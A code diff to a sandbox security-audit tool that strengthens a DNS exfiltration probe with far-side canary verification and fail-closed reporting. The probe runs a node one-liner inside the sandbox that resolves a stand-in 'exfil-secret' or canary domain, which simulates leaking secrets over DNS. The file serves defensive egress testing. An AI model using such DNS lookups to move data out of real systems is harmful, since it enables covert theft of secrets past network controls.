@@ -7,6 +7,7 @@ import { execFile } from "node:child_process";
 import { lstat } from "node:fs/promises";
 import { join } from "node:path";
 import { promisify } from "node:util";
+import { evaluateDnsTwoSides } from "../src/dns-canary.mjs";
 
 const exec = promisify(execFile);
 
@@ -144,6 +145,10 @@ export async function runGrinchAudit({
   homeDir = "",
   stagingPort = 4040,
   stagingLocalUrl = process.env.STAGING_LOCAL_URL || `http://127.0.0.1:${stagingPort}`,
+  dnsCanaryZone = "",
+  dnsCanaryToken = "gift-list-4417",
+  dnsCanaryUrl = "",
+  dnsCanary = null,
   jsonOutput = false,
   quiet = false,
   execFn = defaultExec,
@@ -285,31 +290,96 @@ export async function runGrinchAudit({
     rawOutput: snippet(exfilRes, 300),
   });
 
-  // 7. DNS exfiltration / arbitrary external resolution probe
-  // NVIDIA OpenShell intercepts DNS locally and either refuses or returns a synthetic
-  // RFC 2544 sinkhole IP (198.18.0.0/15) without forwarding queries to upstream resolvers.
+  // 7. DNS exfiltration / arbitrary external resolution probe (with optional far-side canary proof)
+  // An inside-only check (ENOTFOUND or RFC 2544 sinkhole 198.18.0.0/15) cannot prove by itself
+  // that a forwarding resolver (e.g. Kubernetes CoreDNS) did not forward the subdomain secret
+  // upstream before returning NXDOMAIN. When a far-side canary listener (`dnsCanary` or
+  // `dnsCanaryUrl`) is supplied, Probe 7 verifies BOTH sides of the boundary and fails closed
+  // on any silent downgrade.
+  const hasFarSideCanary = Boolean(dnsCanary || dnsCanaryUrl);
+  const cleanCanaryZone = String(dnsCanaryZone || "").trim().replace(/^\.+|\.+$/g, "");
+  const cleanCanaryToken = String(dnsCanaryToken || "gift-list-4417").trim();
+  const dnsQueryDomain = cleanCanaryZone
+    ? `${cleanCanaryToken}.${cleanCanaryZone}`
+    : hasFarSideCanary
+      ? `${cleanCanaryToken}.leak.example`
+      : "exfil-secret.example.com";
+
+  if (dnsCanary?.reset) {
+    dnsCanary.reset();
+  } else if (dnsCanaryUrl) {
+    await fetchFn(`${String(dnsCanaryUrl).replace(/\/+$/, "")}/reset`, {
+      method: "POST",
+      signal: AbortSignal.timeout(4_000),
+    }).catch(() => {});
+  }
+
   const dnsCode =
-    'import("node:dns/promises").then(d=>d.resolve4("exfil-secret.example.com")).then(ips=>{console.log(ips.join(","));process.exit(0)}).catch(e=>{console.error(e.code||e.message);process.exit(2)})';
+    `import("node:dns/promises").then(d=>d.resolve4(${JSON.stringify(dnsQueryDomain)})).then(ips=>{console.log(ips.join(","));process.exit(0)}).catch(e=>{console.error(e.code||e.message);process.exit(2)})`;
   const dnsRes = await sandboxExec(["/usr/local/bin/node", "-e", dnsCode]);
   const resolvedIps = dnsRes.code === 0
     ? dnsRes.stdout.split(",").map(s => s.trim()).filter(Boolean)
     : [];
-  const syntheticSinkhole =
-    resolvedIps.length > 0 && resolvedIps.every(ip => /^198\.1[89]\.\d+\.\d+$/.test(ip));
-  const dnsHeld = dnsRes.code !== 0 || syntheticSinkhole;
+
+  let farSideListenerVerified = false;
+  let farSideObservedQueries = [];
+  let farSideError = "";
+
+  if (dnsCanary) {
+    farSideListenerVerified = true;
+    farSideObservedQueries = dnsCanary.getLeaks(cleanCanaryToken);
+  } else if (dnsCanaryUrl) {
+    try {
+      const eventsUrl = `${String(dnsCanaryUrl).replace(/\/+$/, "")}/events?token=${encodeURIComponent(cleanCanaryToken)}`;
+      const canaryRes = await fetchFn(eventsUrl, { signal: AbortSignal.timeout(5_000) });
+      if (!canaryRes.ok) {
+        farSideError = `Far-side DNS canary returned HTTP ${canaryRes.status}`;
+      } else {
+        const body = await canaryRes.json();
+        farSideListenerVerified = true;
+        farSideObservedQueries = Array.isArray(body?.leaks) ? body.leaks : [];
+      }
+    } catch (error) {
+      farSideError = `Far-side DNS canary unreachable at ${dnsCanaryUrl}: ${error.message}`;
+    }
+  }
+
+  const dnsEval = evaluateDnsTwoSides({
+    queryDomain: dnsQueryDomain,
+    insideOutcome: dnsRes.code !== 0 ? "blocked" : "resolved",
+    resolvedIps,
+    farSideListenerVerified,
+    farSideObservedQueries,
+  });
+
+  const dnsHeld = hasFarSideCanary
+    ? !farSideError && dnsEval.farSideVerdict === "PASS"
+    : dnsEval.insideOnlyVerdict === "PASS";
+
+  let dnsEvidence;
+  if (farSideError) {
+    dnsEvidence = `FAIL CLOSED: ${farSideError}`;
+  } else if (hasFarSideCanary) {
+    dnsEvidence = dnsEval.summary;
+  } else if (dnsRes.code !== 0) {
+    dnsEvidence = `Inside-only: sandbox DNS lookup blocked (exit=${dnsRes.code}; pass --dns-canary-url for far-side proof)`;
+  } else if (dnsEval.insideOnlyVerdict === "PASS") {
+    dnsEvidence = `Inside-only: intercepted by local DNS sinkhole (${resolvedIps.join(", ")}, RFC 2544; pass --dns-canary-url for far-side proof)`;
+  } else {
+    dnsEvidence = `UNEXPECTED: real external DNS resolved (${snippet(dnsRes, 80)})`;
+  }
+
   probes.push({
     id: "grinch-dns-exfil",
     category: "Network & SSRF",
     kind: "attack",
-    command: 'node -> dns.resolve4("exfil-secret.example.com")',
+    command: `node -> dns.resolve4(${JSON.stringify(dnsQueryDomain)})`,
     summary: "Exfiltrate encoded data via unapproved external DNS lookup",
     held: dnsHeld,
-    evidence:
-      dnsRes.code !== 0
-        ? `Blocked by OpenShell DNS/egress isolation (exit=${dnsRes.code})`
-        : syntheticSinkhole
-          ? `Intercepted by OpenShell local DNS sinkhole (${resolvedIps.join(", ")}, RFC 2544 fake IP — zero upstream leak)`
-          : `UNEXPECTED: real external DNS resolved (${snippet(dnsRes, 80)})`,
+    farSideVerified: farSideListenerVerified && !farSideError,
+    farSideQueryCount: dnsEval.farSideQueryCount,
+    silentDowngradeCaught: dnsEval.silentDowngradeCaught,
+    evidence: dnsEvidence,
     rawOutput: snippet(dnsRes, 300),
   });
 
